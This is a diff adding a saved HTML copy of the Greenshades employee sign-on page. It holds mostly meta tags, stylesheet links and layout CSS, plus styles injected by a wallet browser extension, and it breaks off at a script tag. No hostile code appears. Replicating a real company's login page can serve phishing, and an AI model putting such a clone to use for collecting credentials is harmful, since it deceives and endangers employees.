@@ -1,0 +1,2662 @@
+<!doctype html>
+<!-- saved from url=(0061)https://www.greenshadesonline.com/SSO/EmployeeAppBeta/#/login -->
+<html
+    lang="en"
+    style="
+        --global-font-size: 14px;
+        --sso-primary-color: #00783e;
+        --sso-primary-box-shadow-color: #00783e40;
+        --sso-primary-contrast-font-color: #ffffff;
+    "
+>
+    <div id="in-page-channel-node-id" data-channel-name="in_page_channel_05ST1o"></div>
+    <head>
+        <head>
+            <meta http-equiv="Content-Type" content="text/html; charset=UTF-8" />
+            <meta http-equiv="Cache-Control" content="no-cache, no-store, must-revalidate" />
+            <meta http-equiv="Pragma" content="no-cache" />
+            <meta http-equiv="Expires" content="0" />
+            <title>Greenshades Sign On</title>
+            <base href="." />
+            <meta name="viewport" content="width=device-width, initial-scale=1" />
+            <link
+                href="https://cdn.greenshadesonline.com/favicon.ico"
+                rel="icon"
+                type="image/x-icon"
+                crossorigin="use-credentials"
+            />
+            <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0/css/all.min.css">
+            <link rel="canonical" href="https://go.greenshades.com/" />
+            <link rel="preconnect" href="https://fonts.googleapis.com" />
+            <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin />
+            <link
+                href="https://fonts.googleapis.com/css2?family=Inter:wght@400;600;700&display=swap"
+                rel="stylesheet"
+            />
+            <link rel="stylesheet" href="styles.9ab2da9d2e8d52dcfd20.css" />
+            <link
+                href="https://fonts.googleapis.com/css2?family=PT+Serif:ital,wght@0,400;0,700;1,400;1,700&display=swap"
+                rel="stylesheet"
+            />
+            <style>
+            @font-face {
+                font-family: 'Source Sans Pro';
+                src: url('css/SourceSansPro-Regular.woff2') format('woff2');
+                font-weight: 400;
+                font-style: normal;
+            }
+            </style>
+        </head>
+
+        <link
+            rel="stylesheet"
+            href="css/styles.9ab2da9d2e8d52dcfd20.css"
+            media="all"
+            onload="this.media=&#39;all&#39;"
+        />
+        <noscript>
+            <link rel="stylesheet" href="styles.9ab2da9d2e8d52dcfd20.css" />
+        </noscript>
+
+        <style>
+            @keyframes slide-in-one-tap {
+                from {
+                    transform: translateY(80px);
+                }
+                to {
+                    transform: translateY(0px);
+                }
+            }
+
+
+            .trust-hide-gracefully {
+                opacity: 0;
+            }
+            .trust-wallet-one-tap .hidden {
+                display: none;
+            }
+            .trust-wallet-one-tap .semibold {
+                font-weight: 500;
+            }
+            .trust-wallet-one-tap .binance-plex {
+                font-family: "Binance";
+            }
+            .trust-wallet-one-tap .rounded-full {
+                border-radius: 50%;
+            }
+            .trust-wallet-one-tap .flex {
+                display: flex;
+            }
+            .trust-wallet-one-tap .flex-col {
+                flex-direction: column;
+            }
+            .trust-wallet-one-tap .items-center {
+                align-items: center;
+            }
+            .trust-wallet-one-tap .space-between {
+                justify-content: space-between;
+            }
+            .trust-wallet-one-tap .justify-center {
+                justify-content: center;
+            }
+            .trust-wallet-one-tap .w-full {
+                width: 100%;
+            }
+            .trust-wallet-one-tap .box {
+                transition: all 0.5s cubic-bezier(0, 0, 0, 1.43);
+                animation: slide-in-one-tap 0.5s cubic-bezier(0, 0, 0, 1.43);
+                width: 384px;
+                border-radius: 15px;
+                background: #fff;
+                box-shadow: 0px 2px 4px 0px rgba(0, 0, 0, 0.25);
+                position: fixed;
+                right: 30px;
+                bottom: 30px;
+                z-index: 1020;
+            }
+            .trust-wallet-one-tap .header {
+                gap: 15px;
+                border-bottom: 1px solid #e6e6e6;
+                padding: 10px 18px;
+            }
+            .trust-wallet-one-tap .header .left-items {
+                gap: 15px;
+            }
+            .trust-wallet-one-tap .header .title {
+                color: #1e2329;
+                font-size: 18px;
+                font-weight: 600;
+                line-height: 28px;
+            }
+            .trust-wallet-one-tap .header .subtitle {
+                color: #474d57;
+                font-size: 14px;
+                line-height: 20px;
+            }
+            .trust-wallet-one-tap .header .close {
+                color: #1e2329;
+                cursor: pointer;
+            }
+            .trust-wallet-one-tap .body {
+                padding: 9px 18px;
+                gap: 10px;
+            }
+            .trust-wallet-one-tap .body .right-items {
+                gap: 10px;
+                width: 100%;
+            }
+            .trust-wallet-one-tap .body .right-items .wallet-title {
+                color: #1e2329;
+                font-size: 16px;
+                font-weight: 600;
+                line-height: 20px;
+            }
+            .trust-wallet-one-tap .body .right-items .wallet-subtitle {
+                color: #474d57;
+                font-size: 14px;
+                line-height: 20px;
+            }
+            .trust-wallet-one-tap .connect-indicator {
+                gap: 15px;
+                padding: 8px 0;
+            }
+            .trust-wallet-one-tap .connect-indicator .flow-icon {
+                color: #474d57;
+            }
+            .trust-wallet-one-tap .loading-color {
+                color: #fff;
+            }
+            .trust-wallet-one-tap .button {
+                border-radius: 50px;
+                outline: 2px solid transparent;
+                outline-offset: 2px;
+                background-color: rgb(5, 0, 255);
+                border-color: rgb(229, 231, 235);
+                cursor: pointer;
+                text-align: center;
+                height: 45px;
+            }
+            .trust-wallet-one-tap .button .button-text {
+                color: #fff;
+                font-size: 16px;
+                font-weight: 600;
+                line-height: 20px;
+            }
+            .trust-wallet-one-tap .footer {
+                margin: 20px 30px;
+            }
+            .trust-wallet-one-tap .check-icon {
+                color: #fff;
+            }
+            @font-face {
+                font-family: "Binance";
+                src: url(chrome-extension://egjidjbpglichdcondbcbdnbeeppgdph/fonts/BinancePlex-Regular.otf)
+                    format("opentype");
+                font-weight: 400;
+                font-style: normal;
+            }
+            @font-face {
+                font-family: "Binance";
+                src: url(chrome-extension://egjidjbpglichdcondbcbdnbeeppgdph/fonts/BinancePlex-Medium.otf)
+                    format("opentype");
+                font-weight: 500;
+                font-style: normal;
+            }
+            @font-face {
+                font-family: "Binance";
+                src: url(chrome-extension://egjidjbpglichdcondbcbdnbeeppgdph/fonts/BinancePlex-SemiBold.otf)
+                    format("opentype");
+                font-weight: 600;
+                font-style: normal;
+            }
+        </style>
+        <style>
+            .notification[_ngcontent-wgh-c93] {
+                padding-top: 15px;
+                padding-bottom: 25px;
+            }
+            #email[_ngcontent-wgh-c93] {
+                margin-bottom: 32px;
+            }
+            .help-button[_ngcontent-wgh-c93] {
+                color: var(--primary-blue) !important;
+                margin: auto;
+                padding-top: 0 !important;
+                padding-bottom: 0 !important;
+                font-weight: 400 !important;
+                font-size: 20px !important;
+                margin-top: 26px !important;
+            }
+            .wider[_ngcontent-wgh-c93] {
+                min-width: 300px;
+            }
+        </style>
+        <style>
+            [_nghost-wgh-c85] {
+                --logo-height-above-content: 34px;
+                --content-box-vertical-padding: 30px;
+                --logo-top: calc(-1 * calc(var(--logo-height-above-content) + var(--content-box-vertical-padding)));
+                --logo-size: 130px;
+                --logo-container-height: calc(var(--logo-size) + var(--logo-top));
+            }
+            [_nghost-wgh-c85] .register-button[_ngcontent-wgh-c85],
+            [_nghost-wgh-c85] .privacy-button[_ngcontent-wgh-c85] {
+                color: var(--primary-blue) !important;
+                padding: 0 !important;
+                display: inline;
+                font-weight: 400 !important;
+                font-size: 20px !important;
+            }
+            [_nghost-wgh-c85] .pwa-install-button[_ngcontent-wgh-c85] {
+                color: var(--primary-blue) !important;
+                padding: 0 !important;
+                font-weight: 400 !important;
+                font-size: 20px !important;
+            }
+            [_nghost-wgh-c85] .pwa-install-instructions[_ngcontent-wgh-c85] {
+                font-weight: 600;
+                font-size: 14px;
+                line-height: 18px;
+            }
+            [_nghost-wgh-c85] .left-padding[_ngcontent-wgh-c85] {
+                padding-left: 5px;
+            }
+            [_nghost-wgh-c85] .container-button[_ngcontent-wgh-c85] {
+                text-decoration: none;
+            }
+            [_nghost-wgh-c85] .container-button[_ngcontent-wgh-c85] gsr-button[_ngcontent-wgh-c85] {
+                font-size: 14px !important;
+            }
+            [_nghost-wgh-c85] .pwaBannerLogo[_ngcontent-wgh-c85] {
+                border-radius: 50%;
+                background-image: var(--sso-company-logo);
+                background-position: center;
+                background-size: contain;
+                width: 40px;
+                height: 40px;
+            }
+            [_nghost-wgh-c85] .pwaWelcome[_ngcontent-wgh-c85] {
+                font-weight: 400;
+                font-size: 14px;
+                line-height: 18px;
+                font-family: "PT Serif PRO";
+            }
+            [_nghost-wgh-c85] .pwaCompany[_ngcontent-wgh-c85] {
+                font-weight: 600;
+                font-size: 16px;
+                line-height: 21px;
+                font-family: "Source Sans Pro";
+            }
+            [_nghost-wgh-c85] .pwaCompanySwitcher[_ngcontent-wgh-c85] {
+                display: flex;
+                flex-direction: row;
+                align-items: center;
+                width: 85%;
+                margin: 8px auto 16px;
+            }
+            [_nghost-wgh-c85] .pwaBannerText[_ngcontent-wgh-c85] {
+                margin: auto;
+            }
+            [_nghost-wgh-c85] .pwaChangeLink[_ngcontent-wgh-c85] {
+                color: var(--sso-product-interaction-blue);
+                padding-bottom: 0 !important;
+                padding-top: 17px !important;
+            }
+            [_nghost-wgh-c85] .new-user[_ngcontent-wgh-c85] {
+                font-size: 20px;
+                margin: 0 !important;
+                box-shadow: none !important;
+            }
+            [_nghost-wgh-c85] .box-aligment[_ngcontent-wgh-c85],
+            [_nghost-wgh-c85] .box-aligment-2[_ngcontent-wgh-c85] {
+                padding: 0;
+            }
+            @media (min-width: 600px) {
+                [_nghost-wgh-c85] .box-aligment[_ngcontent-wgh-c85] {
+                    padding: 0;
+                    width: -moz-fit-content;
+                    width: fit-content;
+                    margin-left: auto;
+                }
+            }
+            @media (min-width: 600px) and (max-width: 1024px) {
+                [_nghost-wgh-c85] .box-aligment[_ngcontent-wgh-c85] {
+                    margin-right: auto;
+                }
+            }
+            @media (min-width: 600px) {
+                [_nghost-wgh-c85] .box-aligment-2[_ngcontent-wgh-c85] {
+                    width: -moz-fit-content;
+                    width: fit-content;
+                    margin-left: auto;
+                }
+            }
+            @media (min-width: 600px) and (max-width: 1024px) {
+                [_nghost-wgh-c85] .box-aligment-2[_ngcontent-wgh-c85] {
+                    margin-right: auto;
+                }
+            }
+            @media (min-width: 600px) {
+                [_nghost-wgh-c85] .box-aligment-2[_ngcontent-wgh-c85] #main-content[_ngcontent-wgh-c85] {
+                    margin-left: 0 !important;
+                    box-shadow: none !important;
+                }
+            }
+            @media (min-width: 1440px) {
+                [_nghost-wgh-c85] .top-screen[_ngcontent-wgh-c85] {
+                    margin-top: 56px;
+                }
+            }
+            @media (min-width: 1921px) {
+                [_nghost-wgh-c85] .top-screen[_ngcontent-wgh-c85] {
+                    margin-top: 164px;
+                }
+            }
+            @media (width: 1920px) {
+                [_nghost-wgh-c85] .top-screen[_ngcontent-wgh-c85] {
+                    margin-top: 70px;
+                }
+            }
+            @media (min-width: 1920px) {
+                [_nghost-wgh-c85] #main-content[_ngcontent-wgh-c85] {
+                    min-height: 544px !important;
+                }
+                [_nghost-wgh-c85] .new-logo[_ngcontent-wgh-c85] {
+                    top: 350px !important;
+                }
+            }
+            .captcha-button[_ngcontent-wgh-c85] {
+                color: var(--primary-blue) !important;
+                padding: 0 !important;
+                display: inline;
+                font-size: 14px !important;
+                font-weight: 400 !important;
+            }
+            div#new-user-content[_ngcontent-wgh-c85] {
+                padding-top: 14px !important;
+                padding-bottom: 14px !important;
+            }
+            #gs-footer-privacy-tc[_ngcontent-wgh-c85],
+            #gs-footer-privacy-tc-mobile[_ngcontent-wgh-c85] {
+                margin-top: 14px !important;
+            }
+            #outer-container[_ngcontent-wgh-c85] {
+                height: 100vh;
+                font-family: var(--sso-font-family);
+                font-size: var(--sso-font-size);
+                min-height: 100%;
+                min-width: 300px;
+                display: inline-block;
+                width: 100%;
+            }
+            #outer-container[_ngcontent-wgh-c85] .background-img-container[_ngcontent-wgh-c85] {
+                position: absolute;
+                width: 50%;
+            }
+            #outer-container[_ngcontent-wgh-c85]
+                .background-img-container[_ngcontent-wgh-c85]
+                img#background-img[_ngcontent-wgh-c85] {
+                width: 735px;
+                height: 800px;
+                position: relative;
+                right: var(--content-box-vertical-padding);
+                display: flex;
+                top: -60px;
+                left: -60px;
+                z-index: -1;
+            }
+            #outer-container[_ngcontent-wgh-c85] #top-bar[_ngcontent-wgh-c85] {
+                background-color: #fff;
+                border-bottom: 1px solid #ccc;
+                position: relative;
+                z-index: 9;
+            }
+            #outer-container[_ngcontent-wgh-c85] #top-bar[_ngcontent-wgh-c85] #top-bar-content[_ngcontent-wgh-c85] {
+                margin: 0 auto;
+                padding: 1em;
+                display: flex;
+                flex-direction: column;
+                justify-content: center;
+                align-content: center;
+            }
+            #outer-container[_ngcontent-wgh-c85]
+                #top-bar[_ngcontent-wgh-c85]
+                #top-bar-content[_ngcontent-wgh-c85]
+                > *[_ngcontent-wgh-c85] {
+                display: flex;
+                justify-content: center;
+                align-content: center;
+                white-space: pre-wrap;
+                text-align: center;
+            }
+            #outer-container[_ngcontent-wgh-c85] .gs-container[_ngcontent-wgh-c85] {
+                padding-left: 0;
+                padding-right: 0;
+            }
+            #outer-container[_ngcontent-wgh-c85] .gs-title[_ngcontent-wgh-c85] {
+                line-height: 42px;
+            }
+            #outer-container[_ngcontent-wgh-c85] .company-box[_ngcontent-wgh-c85] {
+                margin-top: 146px;
+                margin-left: 120px;
+            }
+            #outer-container[_ngcontent-wgh-c85] .company-box[_ngcontent-wgh-c85] .cta[_ngcontent-wgh-c85] {
+                font-size: 52px;
+                font-weight: 700;
+                color: var(--neutral-gray-1);
+                font-family: var(--pt-serif-font);
+                white-space: pre-line;
+                display: inline-grid;
+            }
+            #outer-container[_ngcontent-wgh-c85] .company-box[_ngcontent-wgh-c85] .tagline[_ngcontent-wgh-c85] {
+                font-size: var(--sso-tagline-size);
+                font-weight: 500;
+                color: var(--sso-primary-color);
+                white-space: pre-wrap;
+                max-height: 40vh;
+                overflow: auto;
+            }
+            #outer-container[_ngcontent-wgh-c85] .company-box[_ngcontent-wgh-c85] .powered-by[_ngcontent-wgh-c85] {
+                position: absolute;
+            }
+            #outer-container[_ngcontent-wgh-c85] .company-box[_ngcontent-wgh-c85] .new-logo[_ngcontent-wgh-c85] {
+                position: relative;
+                left: 0px;
+                float: left;
+                top: 388px;
+            }
+            @media (min-width: 1280px) and (max-width: 1439px) {
+                #outer-container[_ngcontent-wgh-c85] .company-box[_ngcontent-wgh-c85] {
+                    margin-left: 24px !important;
+                }
+            }
+            @media (min-width: 1024px) and (max-width: 1279px) {
+                #outer-container[_ngcontent-wgh-c85] .company-box[_ngcontent-wgh-c85] {
+                    margin-left: 0 !important;
+                    margin-top: 155px !important;
+                }
+                #outer-container[_ngcontent-wgh-c85] #background-img[_ngcontent-wgh-c85] {
+                    margin-left: 0 !important;
+                    margin-right: 0 !important;
+                    left: -90px !important;
+                    top: -134px !important;
+                }
+                #outer-container[_ngcontent-wgh-c85] .content.centered-content[_ngcontent-wgh-c85] {
+                    margin-bottom: 0 !important;
+                }
+                #outer-container[_ngcontent-wgh-c85] #main-content[_ngcontent-wgh-c85] {
+                    min-height: 544px !important;
+                    margin-top: -16px !important;
+                }
+                #outer-container[_ngcontent-wgh-c85] .new-logo[_ngcontent-wgh-c85] {
+                    top: 333px !important;
+                    margin-bottom: 0 !important;
+                }
+                #outer-container[_ngcontent-wgh-c85] .background-img-container[_ngcontent-wgh-c85] {
+                    height: 0px;
+                }
+                #outer-container[_ngcontent-wgh-c85] .top-screen[_ngcontent-wgh-c85] {
+                    padding-bottom: 0;
+                }
+            }
+            #outer-container[_ngcontent-wgh-c85] .content[_ngcontent-wgh-c85] {
+                position: relative;
+                width: 496px;
+                min-width: 320px;
+                text-align: center;
+            }
+            #outer-container[_ngcontent-wgh-c85] .content.content-box[_ngcontent-wgh-c85] {
+                background-color: #fff;
+                border-width: 1px;
+                margin: 20px 0 24px 72px;
+                padding: var(--content-box-vertical-padding) 24px;
+                background: #ffffff;
+                box-shadow: 0 3px 6px -1px #35629740;
+                border-radius: 5px;
+            }
+            #outer-container[_ngcontent-wgh-c85] .content.centered-content[_ngcontent-wgh-c85] {
+                margin: 12px 0 39px 72px;
+                font-size: 14px;
+            }
+            #outer-container[_ngcontent-wgh-c85] #side-bar-container[_ngcontent-wgh-c85] {
+                width: 50%;
+                vertical-align: top;
+                display: inline-block;
+            }
+            #outer-container[_ngcontent-wgh-c85] #side-bar-container-2[_ngcontent-wgh-c85] {
+                vertical-align: top;
+                display: inline-block;
+            }
+            #outer-container[_ngcontent-wgh-c85]
+                #side-bar-container-2[_ngcontent-wgh-c85]
+                .company-box[_ngcontent-wgh-c85] {
+                margin-left: 78px;
+            }
+            #outer-container[_ngcontent-wgh-c85] #main-content-container[_ngcontent-wgh-c85] {
+                margin: 0 0 0 -57px;
+                padding: 0;
+                border: 0;
+                outline: 0;
+                font-size: 100%;
+                font: inherit;
+                vertical-align: baseline;
+                background: transparent;
+                display: inline-block;
+            }
+            #outer-container[_ngcontent-wgh-c85]
+                #main-content-container[_ngcontent-wgh-c85]
+                #main-content[_ngcontent-wgh-c85] {
+                margin-top: 61px;
+                position: relative;
+                display: flex;
+                flex-direction: column;
+            }
+            #outer-container[_ngcontent-wgh-c85]
+                #main-content-container[_ngcontent-wgh-c85]
+                #main-content[_ngcontent-wgh-c85]
+                #main-content-except-footer[_ngcontent-wgh-c85] {
+                flex: 1 0 auto;
+                display: flex;
+                flex-direction: column;
+                align-items: center;
+            }
+            #outer-container[_ngcontent-wgh-c85]
+                #main-content-container[_ngcontent-wgh-c85]
+                #main-content[_ngcontent-wgh-c85]
+                #main-content-except-footer[showLogo="true"][_ngcontent-wgh-c85] {
+                justify-content: start;
+            }
+            @media (max-width: 600px) {
+                #outer-container[_ngcontent-wgh-c85]
+                    #main-content-container[_ngcontent-wgh-c85]
+                    #main-content[_ngcontent-wgh-c85]
+                    #main-content-except-footer[showLogo="true"][_ngcontent-wgh-c85] {
+                    padding-top: 0;
+                }
+            }
+            @media (min-width: 600px) {
+                #outer-container[_ngcontent-wgh-c85]
+                    #main-content-container[_ngcontent-wgh-c85]
+                    #main-content[_ngcontent-wgh-c85]
+                    #main-content-except-footer[showLogo="true"][_ngcontent-wgh-c85] {
+                    padding-top: 129px;
+                }
+            }
+            #outer-container[_ngcontent-wgh-c85]
+                #main-content-container[_ngcontent-wgh-c85]
+                #main-content[_ngcontent-wgh-c85]
+                #main-content-except-footer[showLogo="false"][_ngcontent-wgh-c85] {
+                justify-content: center;
+            }
+            #outer-container[_ngcontent-wgh-c85]
+                #main-content-container[_ngcontent-wgh-c85]
+                #main-content[_ngcontent-wgh-c85]
+                #main-content-except-footer[_ngcontent-wgh-c85]
+                i.far.fa-info-circle[_ngcontent-wgh-c85] {
+                height: 60px;
+                font-style: normal;
+                font-weight: 400;
+                font-size: 60px;
+                line-height: 42px;
+                display: flex;
+                align-items: center;
+                text-align: center;
+                color: var(--primary-purple);
+                margin-bottom: 16px;
+                margin-top: 8px;
+            }
+            #outer-container[_ngcontent-wgh-c85]
+                #main-content-container[_ngcontent-wgh-c85]
+                #main-content[_ngcontent-wgh-c85]
+                #main-content-footer[_ngcontent-wgh-c85] {
+                flex-shrink: 0;
+            }
+            #outer-container[_ngcontent-wgh-c85]
+                #main-content-container[_ngcontent-wgh-c85]
+                #main-content[_ngcontent-wgh-c85]
+                #main-content-loading-bar[_ngcontent-wgh-c85] {
+                position: absolute;
+                height: 4px;
+                width: calc(100% + 2px);
+                left: -1px;
+                background: #c4c4c4;
+                top: -4px;
+                overflow: hidden;
+            }
+            #outer-container[_ngcontent-wgh-c85]
+                #main-content-container[_ngcontent-wgh-c85]
+                #main-content[_ngcontent-wgh-c85]
+                #main-content-loading-bar[_ngcontent-wgh-c85]
+                div[_ngcontent-wgh-c85] {
+                background: var(--sso-primary-color);
+                width: 100%;
+                height: 4px;
+                animation: slide 3s infinite linear;
+            }
+            #outer-container[_ngcontent-wgh-c85]
+                #main-content-container[_ngcontent-wgh-c85]
+                #main-content[_ngcontent-wgh-c85]
+                #main-content-overlay[_ngcontent-wgh-c85] {
+                position: absolute;
+                width: 100%;
+                height: 100%;
+                background-color: #ffffffb8;
+                left: 0;
+                top: 0;
+                z-index: 30;
+            }
+            #outer-container[_ngcontent-wgh-c85]
+                #main-content-container[_ngcontent-wgh-c85]
+                #main-content[_ngcontent-wgh-c85]
+                .back-login[_ngcontent-wgh-c85] {
+                position: absolute;
+                left: 1em;
+                top: 24px;
+                color: var(--primary-blue);
+                text-decoration: none;
+            }
+            #outer-container[_ngcontent-wgh-c85]
+                #main-content-container[_ngcontent-wgh-c85]
+                #main-content[_ngcontent-wgh-c85]
+                .back-login[_ngcontent-wgh-c85]
+                i[_ngcontent-wgh-c85] {
+                padding-right: 8px;
+            }
+            #outer-container[_ngcontent-wgh-c85]
+                #main-content-container[_ngcontent-wgh-c85]
+                #main-content[_ngcontent-wgh-c85]
+                .back-login[_ngcontent-wgh-c85]:hover {
+                text-decoration: underline;
+            }
+            #outer-container[_ngcontent-wgh-c85]
+                #main-content-container[_ngcontent-wgh-c85]
+                #main-content[_ngcontent-wgh-c85]
+                .company-logo-container[_ngcontent-wgh-c85]
+                .company-logo[_ngcontent-wgh-c85] {
+                border-radius: 50%;
+                height: var(--logo-size);
+                width: var(--logo-size);
+                position: relative;
+                top: var(--logo-top);
+                box-shadow: 1px 5px 11px -3px #00000040;
+                background-repeat: no-repeat;
+                background-position: center;
+                background-size: var(--sso-company-logo-background-size);
+                background-color: #fff;
+                margin: 0 auto;
+                background-image: var(--sso-company-logo);
+                z-index: 31;
+            }
+            @media (max-width: 1024px) {
+                #outer-container[_ngcontent-wgh-c85]
+                    #main-content-container[_ngcontent-wgh-c85]
+                    #main-content[_ngcontent-wgh-c85]
+                    .company-logo-container[_ngcontent-wgh-c85]
+                    .company-logo[_ngcontent-wgh-c85] {
+                    position: unset;
+                }
+            }
+            #outer-container[_ngcontent-wgh-c85]
+                #main-content-container[_ngcontent-wgh-c85]
+                #main-content[_ngcontent-wgh-c85]
+                .company-logo-container[_ngcontent-wgh-c85]
+                .company-logo[_ngcontent-wgh-c85]
+                #company-logo-overlay[_ngcontent-wgh-c85] {
+                border-radius: 50%;
+                position: absolute;
+                width: 100%;
+                height: var(--logo-size);
+                background-color: #ffffffb8;
+                left: 0;
+                top: 0;
+                z-index: 32;
+            }
+            #outer-container[_ngcontent-wgh-c85]
+                #main-content-container[_ngcontent-wgh-c85]
+                #main-content[_ngcontent-wgh-c85]
+                h1[_ngcontent-wgh-c85] {
+                margin: 0.4em 0;
+            }
+            #outer-container[_ngcontent-wgh-c85]
+                #main-content-container[_ngcontent-wgh-c85]
+                #main-content[_ngcontent-wgh-c85]
+                h2[_ngcontent-wgh-c85],
+            #outer-container[_ngcontent-wgh-c85]
+                #main-content-container[_ngcontent-wgh-c85]
+                #main-content[_ngcontent-wgh-c85]
+                p[_ngcontent-wgh-c85] {
+                margin: 0;
+            }
+            #outer-container[_ngcontent-wgh-c85]
+                #main-content-container[_ngcontent-wgh-c85]
+                #main-content[_ngcontent-wgh-c85]
+                h2.actionTitle[_ngcontent-wgh-c85] {
+                font-size: 40px;
+                white-space: pre-wrap;
+            }
+            #outer-container[_ngcontent-wgh-c85]
+                #main-content-container[_ngcontent-wgh-c85]
+                #main-content[_ngcontent-wgh-c85]
+                h2.margin-top-bottom[_ngcontent-wgh-c85] {
+                margin-top: 44px;
+                margin-bottom: 22px;
+            }
+            #outer-container[_ngcontent-wgh-c85]
+                #main-content-container[_ngcontent-wgh-c85]
+                #main-content[_ngcontent-wgh-c85]
+                .actionDescription[_ngcontent-wgh-c85] {
+                margin-top: 10px;
+                font-size: 16px;
+                color: #000;
+            }
+            #outer-container[_ngcontent-wgh-c85]
+                #main-content-container[_ngcontent-wgh-c85]
+                .notification-container[_ngcontent-wgh-c85] {
+                margin: 15px 0;
+            }
+            @media (min-width: 1024px) {
+                .company-logo-container[_ngcontent-wgh-c85] {
+                    height: var(--logo-container-height);
+                    position: absolute;
+                    top: 5%;
+                }
+            }
+            .logo-container[_ngcontent-wgh-c85] {
+                display: flex;
+                align-items: center;
+                justify-content: center;
+            }
+            @media (min-width: 1024px) {
+                .logo-container[_ngcontent-wgh-c85] {
+                    display: none;
+                }
+            }
+            .logo-container[_ngcontent-wgh-c85] .powered-by[_ngcontent-wgh-c85] {
+                position: inherit !important;
+            }
+            @media (max-width: 1024px) {
+                #outer-container[_ngcontent-wgh-c85] #side-bar-container[_ngcontent-wgh-c85] {
+                    display: none;
+                }
+                #outer-container[_ngcontent-wgh-c85] #main-content-container[_ngcontent-wgh-c85] {
+                    width: 100%;
+                    margin-left: 0;
+                }
+                #outer-container[_ngcontent-wgh-c85]
+                    #main-content-container[_ngcontent-wgh-c85]
+                    .company-logo-container[_ngcontent-wgh-c85] {
+                    height: var(--logo-container-height);
+                    position: absolute;
+                    top: 5%;
+                }
+                #outer-container[_ngcontent-wgh-c85]
+                    #main-content-container[_ngcontent-wgh-c85]
+                    #main-content[_ngcontent-wgh-c85],
+                #outer-container[_ngcontent-wgh-c85]
+                    #main-content-container[_ngcontent-wgh-c85]
+                    #new-user-content[_ngcontent-wgh-c85],
+                #outer-container[_ngcontent-wgh-c85]
+                    #main-content-container[_ngcontent-wgh-c85]
+                    .centered-content[_ngcontent-wgh-c85] {
+                    margin-left: auto;
+                    margin-right: auto;
+                }
+                #outer-container[_ngcontent-wgh-c85]
+                    #main-content-container[_ngcontent-wgh-c85]
+                    .background-img-container[_ngcontent-wgh-c85] {
+                    width: 100%;
+                }
+                #outer-container[_ngcontent-wgh-c85]
+                    #main-content-container[_ngcontent-wgh-c85]
+                    .background-img-container[_ngcontent-wgh-c85]
+                    #background-img[_ngcontent-wgh-c85] {
+                    margin-left: auto;
+                    margin-right: auto;
+                }
+                .powered-by[_ngcontent-wgh-c85] {
+                    text-align: center;
+                    position: relative;
+                    bottom: 30px;
+                    width: auto;
+                    height: auto;
+                    left: auto;
+                    margin-bottom: 72px;
+                }
+            }
+            @media (max-height: 750px) {
+                #outer-container[_ngcontent-wgh-c85] .content[_ngcontent-wgh-c85] {
+                    padding: 10px;
+                }
+                #outer-container[_ngcontent-wgh-c85]
+                    #main-content-container[_ngcontent-wgh-c85]
+                    #main-content[_ngcontent-wgh-c85] {
+                    margin-top: 60px;
+                }
+            }
+            @media (max-width: 768px) {
+                .hide-web[_ngcontent-wgh-c85] {
+                    display: block !important;
+                }
+                .hide-mob[_ngcontent-wgh-c85] {
+                    display: none !important;
+                }
+            }
+            .language-selector {
+                min-width: 70px !important;
+                width: 70px !important;
+            }
+            .language-selector gsr-button.gsr-button__small.gsr-button__secondary {
+                min-width: 70px !important;
+                width: 70px !important;
+            }
+            .language-selector gsr-button.active.gsr-button__small.gsr-button__primary {
+                min-width: 70px;
+                width: 70px;
+            }
+            .language-selector i.gsr-btn-icon.fas.right-glyph {
+                margin-left: 4px !important;
+            }
+            .language-modal-backdrop[_ngcontent-wgh-c85] {
+                position: fixed;
+                top: 0;
+                bottom: 0;
+                left: 0;
+                right: 0;
+                background: #000000;
+                opacity: 0.3;
+                z-index: 1;
+            }
+            .language-modal[_ngcontent-wgh-c85] {
+                display: block;
+                align-items: center;
+                z-index: 2;
+                flex-direction: column;
+                top: calc(50% - 93px);
+                left: calc(50% - 150px);
+                border-radius: 4px;
+                width: 300px;
+                position: fixed;
+                background: white;
+            }
+            .language-modal-close[_ngcontent-wgh-c85] {
+                position: absolute;
+                cursor: pointer;
+                top: 10px;
+                right: 12px;
+                float: right;
+                font-size: 20px;
+                color: #000;
+            }
+            .language-modal-mobile-container[_ngcontent-wgh-c85] {
+                display: flex;
+                flex-direction: column;
+                justify-content: center;
+                align-items: center;
+                margin-top: 10%;
+            }
+            .language-row-container[_ngcontent-wgh-c85] {
+                display: flex;
+                flex-direction: column;
+                align-items: start;
+                padding: 16px;
+            }
+            .language-row[_ngcontent-wgh-c85] {
+                display: flex;
+                justify-content: center;
+                align-items: center;
+                padding: 8px;
+            }
+            .language-radio[_ngcontent-wgh-c85] {
+                height: 20px;
+                width: 20px;
+            }
+            .language-row-txt[_ngcontent-wgh-c85] {
+                font-size: 16px;
+                margin-left: 8px;
+                padding-top: 2px;
+            }
+            @media (max-width: 600px) {
+                .sso-footer-content[_ngcontent-wgh-c85] {
+                    margin-top: 45px;
+                }
+                .grecaptcha-badge[_ngcontent-wgh-c85] {
+                    visibility: hidden;
+                }
+                #outer-container[_ngcontent-wgh-c85]
+                    #main-content-container[_ngcontent-wgh-c85]
+                    .company-logo-container[_ngcontent-wgh-c85] {
+                    height: auto;
+                    position: relative;
+                    top: auto;
+                    margin: auto;
+                }
+                #outer-container[_ngcontent-wgh-c85]
+                    #main-content-container[_ngcontent-wgh-c85]
+                    #main-content[_ngcontent-wgh-c85],
+                #outer-container[_ngcontent-wgh-c85]
+                    #main-content-container[_ngcontent-wgh-c85]
+                    #new-user-content[_ngcontent-wgh-c85],
+                #outer-container[_ngcontent-wgh-c85]
+                    #main-content-container[_ngcontent-wgh-c85]
+                    .centered-content[_ngcontent-wgh-c85] {
+                    width: auto;
+                    margin-right: 0;
+                    margin-left: 0;
+                    margin-top: 0;
+                    margin-bottom: 24px !important;
+                    border: 0;
+                }
+                .background-img-container[_ngcontent-wgh-c85] {
+                    display: none;
+                }
+            }
+            @keyframes slide {
+                0% {
+                    transform: translate(-100%);
+                    width: calc(100% / 3);
+                }
+                50% {
+                    transform: translate(0);
+                    width: calc(100% / 2);
+                }
+                to {
+                    transform: translate(100%);
+                    width: 100%;
+                }
+            }
+            .w100[_ngcontent-wgh-c85] {
+                width: 100%;
+            }
+            .centered-content[_ngcontent-wgh-c85] .normal-text {
+                color: #000;
+                font-size: 14px;
+            }
+            .hide-web[_ngcontent-wgh-c85] {
+                display: none;
+            }
+            .hide-mob[_ngcontent-wgh-c85] {
+                display: block;
+            }
+            h2[_ngcontent-wgh-c85] {
+                white-space: pre-line;
+            }
+        </style>
+        <script
+            type="text/javascript"
+            async=""
+            charset="utf-8"
